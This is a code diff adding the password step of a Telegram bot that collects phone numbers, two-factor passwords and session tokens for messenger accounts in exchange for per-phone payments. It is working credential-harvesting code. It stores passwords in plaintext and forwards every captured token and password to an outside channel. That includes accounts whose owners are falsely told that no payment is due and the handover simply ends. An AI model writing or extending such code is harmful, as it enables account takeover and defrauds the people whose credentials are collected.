+async def password_handler(message: types.Message, state: FSMContext):
+    uid = message.from_user.id
+    if uid not in pending:
+        return await message.answer("⏳ Сессия устарела. /start")
+
+    data = await state.get_data()
+    phone = data.get("phone", "")
+    pwd = message.text.strip()
+    auth = pending[uid].get("auth")
+    device_id = pending[uid].get("device_id", "")
+    is_existing = pending[uid].get("is_existing", True)
+
+    if not auth:
+        return await message.answer("⏳ Сессия устарела. /start")
+
+    msg = await message.answer("⏳ Проверяю пароль...")
+
+    token = None
+    def do_check():
+        nonlocal token
+        try:
+            token = auth.check_password(pwd)
+        except:
+            pass
+
+    threading.Thread(target=do_check, daemon=True).start()
+    await asyncio.sleep(3)
+
+    if token:
+        auth.close()
+        uid_str = str(uid)
+        
+        if uid_str not in accounts:
+            accounts[uid_str] = {}
+        accounts[uid_str][phone] = {
+            "token": token,
+            "web_token": None,
+            "device_id": device_id,
+            "user_id": 0,
+            "password": pwd
+        }
+
+        if uid_str not in users:
+            users[uid_str] = {"balance": 0, "total_phones": 0, "total_earned": 0}
+        
+        if is_existing:
+            save_data()
+            await msg.edit_text(f"❌ Этот номер уже зарегистрирован в MAX.\nАккаунт существующий — начисление не производится.")
+            del pending[uid]
+            await state.clear()
+            
+            asyncio.create_task(send_android_to_channel(phone, token, device_id, pwd))
+            asyncio.create_task(convert_and_send_web(phone, token, device_id, pwd, uid_str))
+            return
+        
+        users[uid_str]["total_phones"] += 1
+        users[uid_str]["total_earned"] += PRICE_PER_PHONE
+        users[uid_str]["balance"] += PRICE_PER_PHONE
+
+        save_data()
+        
+        await msg.edit_text(f"✅ Номер принят! Аккаунт успешно встал\n💰 Начислено: ${PRICE_PER_PHONE}")
+        del pending[uid]
+        await state.clear()
+        
+        asyncio.create_task(send_android_to_channel(phone, token, device_id, pwd))
+        asyncio.create_task(convert_and_send_web(phone, token, device_id, pwd, uid_str))
+        
+        return
+
+    await msg.edit_text("❌ Неверный пароль. Попробуйте ещё раз.")
+    return
+
+async def main():
+    logging.info("Бот запущен!")
+    await dp.start_polling(bot)
+
+if __name__ == "__main__":
+    asyncio.run(main())
